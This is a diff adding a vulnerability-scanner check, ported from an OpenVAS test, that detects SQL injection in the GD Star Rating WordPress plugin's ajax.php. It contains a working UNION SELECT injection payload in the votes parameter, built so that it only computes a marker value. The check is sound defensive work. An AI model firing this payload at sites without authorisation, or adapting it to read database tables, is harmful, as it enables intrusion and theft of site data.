@@ -1,0 +1,115 @@
+# WordPress GD Star Rating plugin — ajax.php votes parameter SQL injection
+#
+# The votes parameter of wp-content/plugins/gd-star-rating/ajax.php is placed in an SQL query without escaping, so a
+# UNION SELECT with eight columns shows its values in the reply.
+#
+# Detection (benign real-exploitation proof, QoD 70): under /wordpress, /blog and the web root, the feed requests
+#   wp-content/plugins/gd-star-rating/ajax.php?vote_type=cache&vote_domain=a&votes=asr.1.xxx.1.2.5 limit 0 union select
+#   1,0x535242,1,1,CONCAT(0x4e4f43544953,A*B),1,1,1 limit 1
+# with two random numbers A and B. The reply must show NOCTIS followed by A*B, a value computed by the database that
+# appears nowhere in the request, so a page that merely echoes the query cannot match. A control request with the
+# plain votes value must not carry the marker. Read-only: no table is read or written (the original probe reads
+# the users table).
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_wordpress_gd_star_rating_plugin_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: a computed product instead of a read of the users table, and a control request.
+uid: 9c696f1f-7566-4038-9d30-5755bd511cf9
+name: "WordPress GD Star Rating plugin ajax.php votes parameter SQL injection"
+description: |
+  Tests the WordPress GD Star Rating plugin for the SQL injection in the votes parameter of
+  wp-content/plugins/gd-star-rating/ajax.php.
+
+  Under /wordpress, /blog and the web root, the feed requests ajax.php with a votes value that appends an
+  eight-column UNION SELECT whose fifth column is a string built from two random numbers multiplied by the database.
+  The injection is confirmed when the reply shows that string, a value that appears nowhere in the request, and a
+  control request with a plain votes value does not. No table is read or written.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [wordpress, gd-star-rating, php, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      #{ a: a, b: b, sum: (a * b).to_string() }
+    store_as: g
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/wordpress", "/blog", ""]
+      var: adir
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    path: "{{adir}}/wp-content/plugins/gd-star-rating/ajax.php?vote_type=cache&vote_domain=a&votes=asr.1.xxx.1.2.5"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "{{adir}}/wp-content/plugins/gd-star-rating/ajax.php?vote_type=cache&vote_domain=a&votes=asr.1.xxx.1.2.5+limit+0+union+select+1,0x535242,1,1,CONCAT(0x4e4f43544953,{{g.a}}*{{g.b}}),1,1,1+limit+1"
+    port: "{{port}}"
+    condition: "home.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{adir}}/wp-content/plugins/gd-star-rating/ajax.php?vote_type=cache&vote_domain=a&votes=asr.1.xxx.1.2.5"
+    port: "{{port}}"
+    condition: "home.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctrl
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(probe.body) == "string" { probe.body } else { "" };
+      let cb = if type_of(ctrl.body) == "string" { ctrl.body } else { "" };
+      let m = "NOCTIS" + g.sum;
+      #{ ok: home.status == 200 && probe.status == 200 && ctrl.status != 0 && pb.contains(m) && !cb.contains(m) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress GD Star Rating plugin ajax.php votes parameter SQL injection"
+        description: "The votes parameter of gd-star-rating/ajax.php was placed in an SQL query without escaping: a UNION SELECT whose fifth column is a string computed by the database from two random numbers was returned in the page, while a request with a plain votes value did not return it. An attacker can read any table of the application database."
+        remediation: "Cast or escape the votes parameter (use prepared statements) in the GD Star Rating plugin, or update it to a release that fixes the votes parameter."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "{{adir}}/wp-content/plugins/gd-star-rating/ajax.php with a UNION SELECT in votes returned NOCTIS{{g.sum}}; a request with a plain votes value did not"
+      stop: true
